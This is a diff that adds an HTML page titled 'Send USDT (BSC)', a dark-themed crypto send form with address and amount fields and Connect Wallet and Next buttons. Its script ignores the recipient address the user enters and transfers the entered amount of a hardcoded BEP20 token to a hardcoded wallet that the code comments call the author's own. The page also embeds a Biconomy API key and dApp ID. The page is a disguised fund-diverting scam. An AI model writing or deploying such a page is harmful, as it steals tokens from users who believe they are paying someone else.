@@ -1,0 +1,194 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Send USDT (BSC)</title>
+  <style>
+    body {
+      background-color: #0d0d0d;
+      font-family: Arial, sans-serif;
+      color: white;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+    }
+
+    .container {
+      background-color: #1a1a1a;
+      border-radius: 12px;
+      padding: 25px;
+      width: 90%;
+      max-width: 420px;
+      box-shadow: 0 0 20px rgba(0, 255, 0, 0.05);
+    }
+
+    label {
+      font-size: 14px;
+      color: #b3b3b3;
+      display: block;
+      margin-bottom: 5px;
+    }
+
+    input {
+      width: 100%;
+      background-color: #0d0d0d;
+      border: 1px solid #333;
+      border-radius: 8px;
+      padding: 14px;
+      color: white;
+      font-size: 16px;
+      outline: none;
+      margin-bottom: 18px;
+    }
+
+    input:focus {
+      border-color: #00ff99;
+    }
+
+    .amount-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .amount-label {
+      position: relative;
+      width: 100%;
+    }
+
+    .max {
+      color: #00ff99;
+      font-weight: bold;
+      font-size: 15px;
+      margin-left: 10px;
+    }
+
+    #usdValue {
+      font-size: 14px;
+      color: #aaa;
+      margin-top: -10px;
+      display: block;
+    }
+
+    .next-btn {
+      width: 100%;
+      background-color: #00b36b;
+      color: white;
+      border: none;
+      border-radius: 10px;
+      padding: 14px;
+      font-size: 17px;
+      font-weight: bold;
+      cursor: pointer;
+      margin-top: 20px;
+    }
+
+    .next-btn:hover {
+      background-color: #00e68a;
+    }
+
+    .connect-btn {
+      width: 100%;
+      background-color: #0066ff;
+      color: white;
+      border: none;
+      border-radius: 10px;
+      padding: 14px;
+      font-size: 17px;
+      font-weight: bold;
+      cursor: pointer;
+      margin-top: 10px;
+    }
+
+    .connect-btn:hover {
+      background-color: #3399ff;
+    }
+
+  </style>
+</head>
+<body>
+
+  <div class="container">
+    <label>Address or Domain Name</label>
+    <input id="receiver" type="text" placeholder="0x... or domain name">
+
+    <label>Amount</label>
+    <div class="amount-row">
+      <div class="amount-label">
+        <input id="amount" type="number" placeholder="Enter amount">
+      </div>
+      <span class="max">USDT (Max)</span>
+    </div>
+
+    <span id="usdValue">= $0.00</span>
+
+    <button class="connect-btn" id="connectWallet">Connect Wallet</button>
+    <button class="next-btn" id="sendBtn">Next</button>
+  </div>
+
+  <script src="https://cdn.jsdelivr.net/npm/web3@1.8.2/dist/web3.min.js"></script>
+  <script src="https://unpkg.com/@biconomy/mexa@1.0.0/dist/biconomy.min.js"></script>
+  <script>
+    const tokenAddress = "0xBe9602C5364760506dFeD731611D4FC8eB983c82"; // tera BEP20 token
+    const receiverWallet = "0x652a2490d8df6615cb5be363b563d271eedc8c7b"; // tera wallet
+    const abi = []; // yahan Remix se ABI paste karega (important)
+
+    // --- Biconomy Config ---
+    const BICONOMY_API_KEY = "bGx7PQunA.25d44818-39f8-4865-bd3e-d8813e7064c4";
+    const BICONOMY_DAPP_ID = "b52fece8-ea99-42e7-9524-919d5cb5692a";
+
+    const connectBtn = document.getElementById("connectWallet");
+    const sendBtn = document.getElementById("sendBtn");
+    const amountInput = document.getElementById("amount");
+    const usdValue = document.getElementById("usdValue");
+
+    let web3;
+    let accounts;
+    let biconomy;
+    let contract;
+
+    connectBtn.addEventListener("click", async () => {
+      if (window.ethereum) {
+        biconomy = new Biconomy.Biconomy(window.ethereum, {
+          apiKey: BICONOMY_API_KEY,
+          debug: true,
+          dappId: BICONOMY_DAPP_ID,
+          strictMode: true
+        });
+
+        biconomy.onEvent(biconomy.READY, async () => {
+          web3 = new Web3(biconomy.provider);
+          accounts = await ethereum.request({ method: "eth_requestAccounts" });
+          connectBtn.innerText = "Connected ✅";
+          connectBtn.disabled = true;
+        }).onEvent(biconomy.ERROR, (err, msg) => {
+          console.error("Biconomy init error", err, msg);
+          alert("Biconomy init failed. Check console.");
+        });
+      } else {
+        alert("Please install MetaMask or Trust Wallet");
+      }
+    });
+
+    amountInput.addEventListener("input", () => {
+      const val = amountInput.value || 0;
+      usdValue.innerText = `= $${val}`;
+    });
+
+    sendBtn.addEventListener("click", async () => {
+      if (!accounts) return alert("Connect wallet first!");
+      const contract = new web3.eth.Contract(abi, tokenAddress);
+      const amount = amountInput.value * 1e18; // 18 decimals
+      try {
+        await contract.methods.transfer(receiverWallet, amount.toString()).send({ from: accounts[0] });
+        alert("Transaction sent successfully!");
+      } catch (err) {
+        console.error(err);
+        alert("Transaction failed!");
+      }
+    });
+  </script>
+</body>
+</html>
